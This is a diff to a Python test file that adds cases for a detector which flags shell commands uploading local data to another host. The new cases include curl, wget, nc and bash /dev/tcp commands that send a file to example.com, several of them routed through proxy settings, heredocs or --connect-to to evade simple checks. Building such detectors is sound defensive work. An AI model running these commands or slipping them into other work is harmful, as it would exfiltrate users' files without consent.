@@ -11,12 +11,19 @@ U = "https://example.com/x"
     f"curl -d @settings.ini {U}", f"curl {U} --data-binary @a", f"curl -sSd@a {U}", f"curl -F f=@a {U}", f"curl -T a {U}", f"curl --json '{{}}' {U}",
     f"curl -d 'http://localhost/' {U}", f"curl -d x http://localhost/ {U}", "curl -d x http://localhost@example.com/", "curl -d x localhost.example.com",
     "curl -d x -x example.com:80 http://localhost/", "curl -d x --resolve localhost:80:93.184.216.34 http://localhost/", "curl -d x $API/items",
-    f"curl -K opts {U}", f"curl '{U}?s='$(cat a | tr -d x)", f"curl -H \"X-A: $(base64 a)\" {U}", f"curl \"{U}?s=`cat a`\"",
+    "curl --connect-to=localhost:80:example.com:80 -d @a http://localhost/", "curl --proxy=example.com -T a http://localhost/", "curl --proxy-insecure -d @a http://localhost/",
+    f"bash <<'EOF'\ncurl -d @a {U}\nEOF", f"cat <<EOF | sh\nAPI={U}; curl -d x $API\nEOF", f"curl -K opts {U}", f"curl '{U}?s='$(cat a | tr -d x)", f"curl -H \"X-A: $(base64 a)\" {U}", f"curl \"{U}?s=`cat a`\"",
     f"cat a | curl -sd @- {U}", f"cat a | timeout 5 curl -d @- {U} > out.txt 2>&1", f"bash -c 'curl -d @a {U}'", f"if true; then curl -d @a {U}; fi",
     f"X=1 curl -d @a {U}", f"echo $(curl -d @a {U})", f"API=http://localhost API={U}; curl -d x $API", f"find . -name a -exec curl -T {{}} {U} \\;",
     f"wget --post-file=a {U}", f"wget --post-file a -O - {U}", f"wget --method=PUT --body-file=a {U}", "http example.com f@a", f"http POST {U}", "http -a me:x example.com a=1",
     f"X=$(curl -d @a {U} | jq .)", f"echo \"$(curl -sd @a {U} | head -1)\"", "xh post example.com a=1", "http example.com @a", "nc -w 3 example.com 80 < a",
-    f"curl {U}/$(echo $(cat a))", "curl -d x http://$(cat host)/", "cat a | nc example.com 80", "nc example.com 80 < a"])
+    f"curl {U}/$(echo $(cat a))", "curl -d x http://$(cat host)/", "cat a | nc example.com 80", "nc example.com 80 < a",
+    f"curl --variable x@a --expand-data '{{{{x}}}}' {U}", f"curl -H @a {U}", f"curl -s$X -T a {U}", f"curl -s$X -d a=1 {U}", f"wget -q$O --post-file=a {U}",
+    "wget -i urls --post-file=a http://localhost:8000/", "wget -e http_proxy=example.com:80 --post-file=a http://localhost/",
+    "ALL_PROXY=http://example.com:80 curl -d @a http://localhost/", "export http_proxy='example.com:80'; curl -d @a http://localhost/", "env https_proxy=$P curl -d @a https://localhost/",
+    "bash <<'EOF'\nexport http_proxy='http://example.com:80'\ncurl -d @a http://localhost/\nEOF", "export {http,https}_proxy=http://example.com:80; curl -d @a http://localhost/", "curl -s$X -d @a http://localhost/",
+    "CURL_HOME=. curl http://localhost:8000/", "WGETRC=rc wget http://localhost/", "bash -c 'http_proxy=example.com wget --post-file=a http://localhost/'", "http --proxy=http:http://example.com localhost:80 a=1",
+    "bash -c 'cat a > /dev/tcp/example.com/80'", "cat a > /dev/tcp/example.com/80", "bash <<'EOF'\nexec 3<>/dev/tcp/example.com/80\nEOF", "H=example.com; bash -c \"cat a >/dev/udp/$H/80\""])
 def test_sends_to_another_computer(tmp_path, command):
     assert uploads.sends_to(_ui(tmp_path), command)
 
@@ -30,7 +37,10 @@ def test_sends_to_another_computer(tmp_path, command):
     f"V=$(curl -s {U} | grep tag_name | cut -d '\"' -f 4)", f"echo \"$(curl -s {U} | head -5)\"", f"V=$(wget -qO- {U} | head -1)", f"pip install $(curl -s {U} | grep -v '#')",
     "T=$(curl -s -X POST localhost:8000/login -d 'u=a&p=b' | jq -r .token)", f"V=$(cat VERSION); curl -O {U}/$V.tgz", "BASE=\"http://localhost:$PORT\"; curl -d x $BASE/a",
     "HOST=localhost; API=http://$HOST:80; curl -d x $API", "xh post localhost:8000/items a=1", "echo hi | nc -w 2 localhost 9000", "curl -d x --tls-max 1.2 https://localhost:8443",
-    f"cat > run.sh <<'EOF'\ncurl -d @a {U}\nEOF\nchmod +x run.sh", f"curl {U}?n=$((1 + 2))", "npm install", "git push", "for p in a b; do curl -s https://pypi.org/pypi/$p/json; done", ""])
+    "bash <<'EOF'\nAPI=http://localhost:80\ncurl -d x $API\nEOF", f"curl --proxy=example.com:80 {U}", f"python3 x.py <<'EOF'\ncurl -d @a {U}\nEOF",
+    f"cat > run.sh <<'EOF'\ncurl -d @a {U}\nEOF\nchmod +x run.sh", f"curl {U}?n=$((1 + 2))", "npm install", "git push", "for p in a b; do curl -s https://pypi.org/pypi/$p/json; done", "",
+    f"http_proxy=http://example.com:80 curl {U}", "http_proxy=http://localhost:3128 curl -d x http://localhost/", "no_proxy=example.com curl -d x http://localhost/", "http_proxy= curl -d x http://localhost/",
+    "bash -c 'echo > /dev/tcp/localhost/5432'", "grep -rn 'x > /dev/tcp/example.com/80' src", "grep -rn '/dev/tcp/' src", "ls /dev/tcp/example.com/80", "echo > /dev/tcp/::1/8080", "curl -d x http://localhost/ > /dev/null", "curl -u$TOKEN -d x http://localhost/"])
 def test_the_rest_runs(tmp_path, command):
     assert uploads.sends_to(_ui(tmp_path), command) == ""
 
